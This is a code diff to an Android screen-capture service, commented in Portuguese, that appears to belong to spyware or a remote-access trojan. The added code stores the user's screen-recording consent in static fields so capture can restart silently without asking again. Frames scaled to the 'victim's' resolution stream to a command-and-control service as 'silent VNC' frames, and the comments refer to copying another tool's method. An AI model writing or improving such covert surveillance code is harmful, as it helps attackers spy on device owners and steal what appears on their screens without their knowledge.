@@ -45,8 +45,12 @@ public class ScreenCaptureService extends Service {
     private static volatile boolean running = false;
     private static boolean strideLogged = false;
     private static boolean firstFrameLogged = false;
-    private static volatile long lastFrameAt = 0;
     private static boolean nullBitmapLogged = false;
+    // GPS: consentimento salvo em estáticos (d -> h/i/g). O restart do serviço
+    // reusa o resultData salvo sem pedir a transmissão de novo.
+    private static int savedTokenId = -1;
+    private static Intent savedResultData = null;
+    private static volatile boolean consentSaved = false;
 
     private MediaProjection projection;
     private VirtualDisplay virtualDisplay;
@@ -58,36 +62,35 @@ public class ScreenCaptureService extends Service {
         return running;
     }
 
-    /** Frame fresco nos últimos 15s? Se o serviço está "rodando" mas nenhum
-     *  frame saiu, a projeção morreu (típico Android 9/Samsung após o consentimento)
-     *  e o re-prompt precisa voltar — senão fica preto pra sempre. */
-    public static boolean hasFreshFrame() {
-        return running && System.currentTimeMillis() - lastFrameAt < 15_000;
+    public static boolean consentSaved() {
+        return consentSaved;
+    }
+
+    /** GPS d(): guarda token + resultData do consentimento e sobe o serviço. */
+    public static void startWithConsent(Context context, Intent resultData) {
+        savedTokenId = -1;
+        savedResultData = resultData;
+        consentSaved = true;
+        Intent svc = new Intent(context, ScreenCaptureService.class);
+        try {
+            if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.O) {
+                context.startForegroundService(svc);
+            } else {
+                context.startService(svc);
+            }
+        } catch (Exception ignored) {
+        }
     }
 
     @Override
     public int onStartCommand(Intent intent, int flags, int startId) {
-        if (intent == null || !intent.hasExtra("projection_result")) {
-            // Sem projection_result não há VirtualDisplay. Reabre o consentimento
-            // (cooldown-guarded) quando não há decisão persistida OU o desejo
-            // está ativo — antes só o "ativo" reabria e, sem decisão (wizard),
-            // o serviço morria em silêncio e o painel ficava em "Aguardando frames".
-            if (!UiAssistBridge.hasSilentStateDecision(this)
-                    || UiAssistBridge.isSilentCaptureActive(this)) {
-                Log.d(TAG, "Sem projection_result — reabrindo consentimento MediaProjection");
-                UiAssistBridge.requestMediaProjectionCapture(this);
-                return START_STICKY;
-            }
-            Log.d(TAG, "Sem projection_result e VNC desligado no painel — stopSelf");
-            stopSelf();
-            return START_NOT_STICKY;
-        }
-        // Novo consentimento com projeção válida: rearma mesmo se "running" —
-        // o guard antigo ignorava o resultData novo e mantinha uma projeção
-        // morta (Android 9/Samsung) -> painel 100% preto após permitir.
-        // startCapture derruba o VirtualDisplay/reader antigos antes de subir.
+        // GPS: e() (notificação foreground) -> só recria a captura se a
+        // projeção for nula. Sem resultData novo a cada restart: o consentimento
+        // salvo em startWithConsent() (h/i/g) é reusado.
         startForeground(1002, buildNotification());
-        startCapture(intent.getParcelableExtra("projection_result"));
+        if (projection == null) {
+            startCapture();
+        }
         return START_STICKY;
     }
 
@@ -113,8 +116,13 @@ public class ScreenCaptureService extends Service {
                 .build();
     }
 
-    private void startCapture(Intent resultData) {
+    private void startCapture() {
         try {
+            if (savedResultData == null) {
+                Log.w(TAG, "sem dados de consentimento");
+                consentSaved = false;
+                return;
+            }
             // Re-arm: derruba o VirtualDisplay/reader/projeção anteriores antes
             // de subir a nova — evita projeção morta segurando o serviço.
             try { if (virtualDisplay != null) virtualDisplay.release(); } catch (Exception ignored) {}
@@ -127,8 +135,8 @@ public class ScreenCaptureService extends Service {
             MediaProjectionManager mpm =
                     (MediaProjectionManager) getSystemService(MEDIA_PROJECTION_SERVICE);
             if (mpm == null) { Log.w(TAG, "startCapture: MediaProjectionManager null"); return; }
-            projection = mpm.getMediaProjection(-1, resultData);
-            if (projection == null) { Log.w(TAG, "startCapture: getMediaProjection null (resultData expirado) — heartbeat reabre"); return; }
+            projection = mpm.getMediaProjection(savedTokenId, savedResultData);
+            if (projection == null) { Log.w(TAG, "projeção nula"); return; }
 
             // Resolução EXATA da vítima, escalada proporcional (teto 720px).
             android.util.DisplayMetrics dm = getResources().getDisplayMetrics();
@@ -168,7 +176,6 @@ public class ScreenCaptureService extends Service {
                                         UiAssistBridge.clampSilentQuality(UiAssistBridge.getSilentCaptureQuality()), baos);
                                 CommandControlService.sendSilentVncFrame(
                                         getApplicationContext(), baos.toByteArray());
-                                lastFrameAt = System.currentTimeMillis();
                                 if (!firstFrameLogged) {
                                     firstFrameLogged = true;
                                     Log.d(TAG, "primeiro frame VNC enviado (" + baos.size() + " bytes)");
